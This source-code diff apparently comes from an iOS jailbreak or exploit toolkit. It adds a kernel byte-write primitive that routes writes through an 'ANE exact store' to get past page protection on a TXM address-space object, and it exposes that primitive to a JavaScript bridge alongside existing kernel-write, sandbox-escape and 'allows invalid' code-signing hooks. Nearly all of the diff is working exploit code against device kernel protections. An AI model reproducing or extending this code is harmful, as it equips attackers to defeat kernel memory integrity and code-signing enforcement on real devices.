@@ -23,6 +23,7 @@
 extern uint64_t r_nsstr_retained(const char *str);
 extern int escape_sbx_demo3(void);
 extern int check_sandbox_var_rw(void);
+extern int krw_kwrite64_exact_blocked(uint64_t address, uint64_t value);
 
 static NSString * const kQuickLoaderHideHomeBarMaterialKitAssets =
     @"/System/Library/PrivateFrameworks/MaterialKit.framework/Assets.car";
@@ -161,6 +162,32 @@ static NSString *ql_txm_set_allows_invalid_named(const char *name, bool enable) 
     char label[64];
     snprintf(label, sizeof(label), "%s", name ?: "(null)");
     return ql_txm_set_allows_invalid_for_proc(ql_proc_for_name(name), label, enable);
+}
+
+// Write one byte through Terminus's ANE exact store instead of the CPU/socket
+// virtual-memory store. On iOS 27 A15 the TXMAddressSpace object is readable
+// but its page is not writable by an ordinary kernel store (that faults in
+// __hib_text / "kernel physical aperture"); the ANE exact path may bypass it.
+static NSString *ql_krw_write8_ane(uint64_t address, uint8_t byte) {
+    if (!ql_is_kernel_ptr(address)) return @"ane_write8: bad address";
+    uint64_t aligned = address & ~7ULL;
+    unsigned shift = (unsigned)((address & 7ULL) * 8ULL);
+    uint64_t old = 0;
+    if (!ql_kread(aligned, &old, sizeof(old))) {
+        return [NSString stringWithFormat:@"ane_write8: read 0x%llx failed",
+                (unsigned long long)aligned];
+    }
+    uint64_t mask = 0xffULL << shift;
+    uint64_t value = (old & ~mask) | ((uint64_t)byte << shift);
+    int rc = krw_kwrite64_exact_blocked(aligned, value);
+    usleep(200000);
+    uint64_t back = 0;
+    int rr = terminus_backend_read(aligned, &back, sizeof(back));
+    return [NSString stringWithFormat:
+            @"ane_write8 addr=0x%llx aligned=0x%llx old=0x%llx new=0x%llx rc=%d readback_rc=%d back=0x%llx",
+            (unsigned long long)address, (unsigned long long)aligned,
+            (unsigned long long)old, (unsigned long long)value, rc, rr,
+            (unsigned long long)back];
 }
 
 static NSMutableDictionary *quickloader_string_values_dictionary(id raw) {
@@ -888,6 +915,16 @@ bool quickloader_run_js_string(NSString *jsCode) {
             if (!ql_is_kernel_ptr(address)) return @(NO);
             uint8_t byte = (uint8_t)[byteValue toUInt32];
             return @(terminus_backend_write(address, &byte, sizeof(byte)) == 0);
+        };
+
+        context[@"krw_write8_ane"] = ^NSString*(JSValue *addressValue, JSValue *byteValue) {
+            if (!quickloader_generation_is_active(runGeneration)) return @"inactive";
+            uint64_t address = js_to_uint64(addressValue);
+            if (!ql_is_kernel_ptr(address)) return @"ane_write8: not kernel";
+            uint8_t byte = (uint8_t)[byteValue toUInt32];
+            NSString *result = ql_krw_write8_ane(address, byte);
+            log_user("[JS] %s\n", result.UTF8String);
+            return result;
         };
 
         context[@"txm_set_allows_invalid"] = ^NSString*(JSValue *pidValue, JSValue *enableValue) {
